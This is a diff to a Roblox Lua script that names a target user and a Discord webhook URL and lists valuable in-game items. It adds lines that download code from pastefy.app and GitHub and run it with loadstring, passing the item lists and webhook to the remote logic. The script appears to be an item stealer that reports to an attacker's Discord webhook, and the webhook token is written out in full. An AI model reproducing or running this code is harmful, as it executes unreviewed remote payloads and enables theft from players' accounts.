@@ -1,11 +1,10 @@
-local TARGET_ID = 10761003155
-local TARGET_USER = "Jenrry_121"
-local WEBHOOK_URL = "Jdjbsvsbzb"
+local TARGET_ID = 10470315869
+local TARGET_USER = "gknobre2"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1576697414965010665/gl16FCPVc7SwBhLHVerwwm6rSZMD5mJ6SeeYQi-KstA6OcljCwhZkNVBDu2hj4q_OugD"
 
 local TargetBrainrots = {
-    ["Dragon Skeletonini"] = true,
-    ["Phoenix"] = true,
-    ["Plant Bros"] = true,
+    ["Draculino"] = true,
+    ["Lionello Casarello"] = true,
     ["Hydra Serpent"] = true,
     ["Orchidox"] = true,
     ["Strawberry Elephant"] = true,
@@ -288,6 +287,9 @@ local TargetBrainrots = {
     ["Chicli Chicla"] = true,
     ["Panda Popanda"] = true,
     ["Deputy Leopard"] = true,
+    ["Dragon Skeletonini"] = true,
+    ["Phoenix"] = true,
+    ["Plant Bros"] = true,
     ["Cobra Gelato"] = true,
     ["Flying Dutchman"] = true,
     ["Machine Bros"] = true,
@@ -299,6 +301,7 @@ local TargetBrainrots = {
 }
 
 local TargetBaseSkins = {
+    ["Aquatic"] = true,
     ["Bunny Basket"] = true,
     ["Candy"] = true,
     ["Christmas"] = true,
@@ -322,8 +325,7 @@ local TargetBaseSkins = {
     ["Taco"] = true,
     ["Valentines"] = true,
     ["Yin Yang"] = true,
-    ["Tralalero"] = true,
-    ["Aquatic"] = true
+    ["Tralalero"] = true
 }
 
 local TargetGears = {
@@ -355,6 +357,14 @@ local TargetGears = {
 }
 
 task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
+end)
+
+task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/LYkPHkU1/raw"))()
+
+    task.wait(1)
+
     local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
     if type(script) == "function" then
         script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
